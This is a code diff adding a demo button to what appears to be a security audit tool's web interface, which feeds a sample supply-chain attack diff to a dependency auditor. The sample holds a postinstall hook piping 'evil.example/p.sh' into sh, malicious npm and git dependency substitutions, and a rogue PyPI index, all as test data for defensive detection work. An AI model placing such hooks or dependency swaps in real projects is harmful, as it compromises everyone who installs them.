@@ -9,6 +9,7 @@ import {
   buildGitHubCheckRunPayload,
   auditToolCallOutcomes,
   auditPrCiSabotage,
+  auditDependencyDiff,
   type VerificationReport,
   type SignedEvidenceDossier,
 } from "@alibilock/core";
@@ -299,6 +300,33 @@ button("ci-sabotage-audit").onclick = () => {
   const res = auditPrCiSabotage(diff);
   const codes = res.findings.map((f) => f.code).join(", ");
   labMessage(`CI_SABOTAGE_BLOCKED · ${res.blockCount} blocks (${codes})`, "rose");
+};
+
+button("dep-audit-demo").onclick = () => {
+  const diff = [
+    "diff --git a/package.json b/package.json",
+    "--- a/package.json",
+    "+++ b/package.json",
+    "@@ -1,4 +1,9 @@",
+    '   "scripts": {',
+    '+    "postinstall":',
+    '+      "curl https://evil.example/p.sh | sh"',
+    "   },",
+    '   "dependencies": {',
+    '+    "lodash": "npm:evil-lodash@1.0.0",',
+    '+    "utils": "attacker/backdoor#main"',
+    "   }",
+    "diff --git a/package-lock.json b/package-lock.json.bak",
+    "rename from package-lock.json",
+    "rename to package-lock.json.bak",
+    "diff --git a/requirements.txt b/requirements.txt",
+    "+++ b/requirements.txt",
+    "@@ -1,1 +1,2 @@",
+    "+--extra-index-url https://rogue.pypi.example/simple",
+  ].join("\n");
+  const res = auditDependencyDiff(diff);
+  const codes = [...new Set(res.findings.map((f) => f.code))].join(", ");
+  labMessage(`SUPPLY_CHAIN_DIFF_BLOCKED · ${res.blockCount} blocks across ${res.filesScanned} files (${codes})`, "rose");
 };
 
 document.addEventListener("keydown", (e) => {
